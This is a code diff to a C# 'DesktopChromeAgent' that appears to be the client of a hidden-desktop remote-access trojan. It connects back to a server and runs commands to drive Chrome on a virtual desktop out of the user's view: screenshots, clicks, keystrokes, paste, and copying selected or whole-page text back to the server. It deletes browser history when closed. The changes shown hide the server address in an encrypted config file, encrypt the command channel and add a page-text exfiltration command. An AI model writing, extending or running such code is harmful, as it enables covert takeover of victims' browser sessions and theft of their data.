@@ -1,9 +1,9 @@
 using System;
 using System.IO;
 using System.Net.Sockets;
+using System.Runtime.InteropServices;
 using System.Text;
 using System.Threading;
-using System.Runtime.InteropServices;
 
 namespace DesktopChromeAgent
 {
@@ -17,8 +17,7 @@ namespace DesktopChromeAgent
         static void Main(string[] args)
         {
             try { SetProcessDPIAware(); } catch { }
-            if (args.Length >= 1 && !string.IsNullOrWhiteSpace(args[0])) ServerIp = args[0].Trim();
-            if (args.Length >= 2 && int.TryParse(args[1], out int parsedPort)) ServerPort = parsedPort;
+            LoadServerConfig();
 
             using (Mutex mutex = new Mutex(true, "Global\\DesktopChromeAgent_SingleInstance", out bool createdNew))
             {
@@ -27,6 +26,22 @@ namespace DesktopChromeAgent
                 workerThread.Start();
                 workerThread.Join();
             }
+        }
+
+        private static void LoadServerConfig()
+        {
+            string localCfg = Path.Combine(AppDomain.CurrentDomain.BaseDirectory, "agent_config.dat");
+            string appDataCfg = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "DesktopChromeAgent", "agent_config.dat");
+            string target = File.Exists(localCfg) ? localCfg : (File.Exists(appDataCfg) ? appDataCfg : null);
+            if (target == null) return;
+
+            try
+            {
+                string[] parts = PacketCrypto.DecryptConfigFromFile(target).Trim().Split(':');
+                if (parts.Length >= 1 && !string.IsNullOrWhiteSpace(parts[0])) ServerIp = parts[0].Trim();
+                if (parts.Length >= 2 && int.TryParse(parts[1].Trim(), out int port)) ServerPort = port;
+            }
+            catch { }
         }
 
         private static void RunAgentLoop()
@@ -41,99 +56,69 @@ namespace DesktopChromeAgent
                         {
                             client.Connect(ServerIp, ServerPort);
                             using (NetworkStream ns = client.GetStream())
-                            using (StreamReader reader = new StreamReader(ns, Encoding.UTF8))
-                            using (BinaryWriter writer = new BinaryWriter(ns, Encoding.UTF8))
                             {
-                                SendLine(writer, $"HELLO|READY|{Environment.MachineName}");
-
-                                string line;
-                                while ((line = reader.ReadLine()) != null)
+                                PacketCrypto.SendEncryptedString(ns, $"HELLO|READY|{Environment.MachineName}");
+                                while (true)
                                 {
-                                    if (string.IsNullOrWhiteSpace(line)) continue;
-                                    string[] parts = line.Split('|');
+                                    byte[] raw = PacketCrypto.ReceiveDecrypted(ns);
+                                    if (raw == null) break;
+                                    string[] parts = Encoding.UTF8.GetString(raw).Split('|');
                                     string cmd = parts[0].ToUpperInvariant();
 
                                     switch (cmd)
                                     {
                                         case "PING":
-                                            SendLine(writer, engine.IsActive ? "PONG|CHROME_ACTIVE" : "PONG|CHROME_IDLE");
+                                            PacketCrypto.SendEncryptedString(ns, engine.IsActive ? "PONG|CHROME_ACTIVE" : "PONG|CHROME_IDLE");
                                             break;
-
                                         case "LAUNCH":
-                                            string url = parts.Length > 1 ? parts[1] : "https://google.com";
-                                            bool launched = engine.LaunchInVirtualDesktop(url);
-                                            SendLine(writer, launched ? "OK|LAUNCHED" : "ERR|USER_CHROME_RUNNING_OR_FAILED");
+                                            bool ok = engine.LaunchInVirtualDesktop(parts.Length > 1 ? parts[1] : "https://google.com");
+                                            PacketCrypto.SendEncryptedString(ns, ok ? "OK|LAUNCHED" : "ERR|USER_CHROME_RUNNING_OR_FAILED");
                                             break;
-
                                         case "CAPTURE":
-                                            byte[] jpeg = engine.CaptureJpeg(75L);
-                                            if (jpeg != null && jpeg.Length > 0)
+                                            byte[] jpg = engine.CaptureJpeg(75L);
+                                            if (jpg != null && jpg.Length > 0)
                                             {
-                                                byte[] header = Encoding.UTF8.GetBytes($"IMG|{jpeg.Length}\n");
-                                                writer.Write(header);
-                                                writer.Write(jpeg);
-                                                writer.Flush();
+                                                byte[] buf = new byte[4 + jpg.Length];
+                                                Encoding.ASCII.GetBytes("IMG|").CopyTo(buf, 0);
+                                                jpg.CopyTo(buf, 4);
+                                                PacketCrypto.SendEncrypted(ns, buf);
                                             }
-                                            else SendLine(writer, "ERR|NOT_ACTIVE");
+                                            else PacketCrypto.SendEncryptedString(ns, "ERR|NOT_ACTIVE");
                                             break;
-
                                         case "CLICK":
                                             if (parts.Length >= 3 && int.TryParse(parts[1], out int x) && int.TryParse(parts[2], out int y))
-                                            {
-                                                engine.SendClick(x, y);
-                                                SendLine(writer, "OK|CLICK");
-                                            }
+                                            { engine.SendClick(x, y); PacketCrypto.SendEncryptedString(ns, "OK|CLICK"); }
                                             break;
-
-                                        case "TEXT":
-                                            if (parts.Length >= 2)
-                                            {
-                                                engine.SendText(parts[1]);
-                                                SendLine(writer, "OK|TEXT");
-                                            }
-                                            break;
-
                                         case "DRAG":
                                             if (parts.Length >= 5 && int.TryParse(parts[1], out int x1) && int.TryParse(parts[2], out int y1) && int.TryParse(parts[3], out int x2) && int.TryParse(parts[4], out int y2))
-                                            { engine.SendDrag(x1, y1, x2, y2); SendLine(writer, "OK|DRAG"); }
+                                            { engine.SendDrag(x1, y1, x2, y2); PacketCrypto.SendEncryptedString(ns, "OK|DRAG"); }
                                             break;
-
-                                        case "COPY":
-                                            string copied = engine.CopySelectedText();
-                                            string b64 = Convert.ToBase64String(Encoding.UTF8.GetBytes(copied ?? ""));
-                                            SendLine(writer, $"CLIP|{b64}");
-                                            break;
-
-                                        case "PASTE":
-                                            if (parts.Length >= 2) { engine.SendPasteText(parts[1]); SendLine(writer, "OK|PASTE"); }
-                                            break;
-
                                         case "WHEEL":
-                                            if (parts.Length >= 2 && int.TryParse(parts[1], out int delta))
-                                            {
-                                                int wx = parts.Length >= 3 && int.TryParse(parts[2], out int px) ? px : 640;
-                                                int wy = parts.Length >= 4 && int.TryParse(parts[3], out int py) ? py : 400;
-                                                engine.SendWheel(delta, wx, wy);
-                                                SendLine(writer, "OK|WHEEL");
-                                            }
+                                            if (parts.Length >= 2 && int.TryParse(parts[1], out int d))
+                                            { engine.SendWheel(d, 640, 400); PacketCrypto.SendEncryptedString(ns, "OK|WHEEL"); }
                                             break;
-
+                                        case "TEXT":
+                                            if (parts.Length >= 2) { engine.SendText(parts[1]); PacketCrypto.SendEncryptedString(ns, "OK|TEXT"); }
+                                            break;
+                                        case "PASTE":
+                                            if (parts.Length >= 2) { engine.SendPasteText(parts[1]); PacketCrypto.SendEncryptedString(ns, "OK|PASTE"); }
+                                            break;
                                         case "KEY":
-                                            if (parts.Length >= 2 && int.TryParse(parts[1], out int vk))
-                                            {
-                                                engine.SendKey(vk);
-                                                SendLine(writer, "OK|KEY");
-                                            }
+                                            if (parts.Length >= 2 && int.TryParse(parts[1], out int vk)) { engine.SendKey(vk); PacketCrypto.SendEncryptedString(ns, "OK|KEY"); }
                                             break;
-
+                                        case "COPY":
+                                            PacketCrypto.SendEncryptedString(ns, $"CLIP|{Convert.ToBase64String(Encoding.UTF8.GetBytes(engine.CopySelectedText() ?? ""))}");
+                                            break;
+                                        case "COPYALL":
+                                            PacketCrypto.SendEncryptedString(ns, $"CLIPALL|{Convert.ToBase64String(Encoding.UTF8.GetBytes(engine.CopyAllPageText() ?? ""))}");
+                                            break;
                                         case "CLOSE":
                                             engine.StopAndDeleteHistory();
-                                            SendLine(writer, "OK|CLOSED_AND_CLEANED");
+                                            PacketCrypto.SendEncryptedString(ns, "OK|CLOSED_AND_CLEANED");
                                             break;
-
                                         case "DISCONNECT":
                                         case "EXIT":
-                                            SendLine(writer, "OK|AGENT_TERMINATED");
+                                            PacketCrypto.SendEncryptedString(ns, "OK|AGENT_TERMINATED");
                                             engine.StopAndDeleteHistory();
                                             try { client.Close(); } catch { }
                                             Environment.Exit(0);
@@ -146,13 +131,6 @@ namespace DesktopChromeAgent
                     catch { Thread.Sleep(4000); }
                 }
             }
-        }
-
-        private static void SendLine(BinaryWriter writer, string message)
-        {
-            byte[] data = Encoding.UTF8.GetBytes(message + "\n");
-            writer.Write(data);
-            writer.Flush();
         }
     }
 }
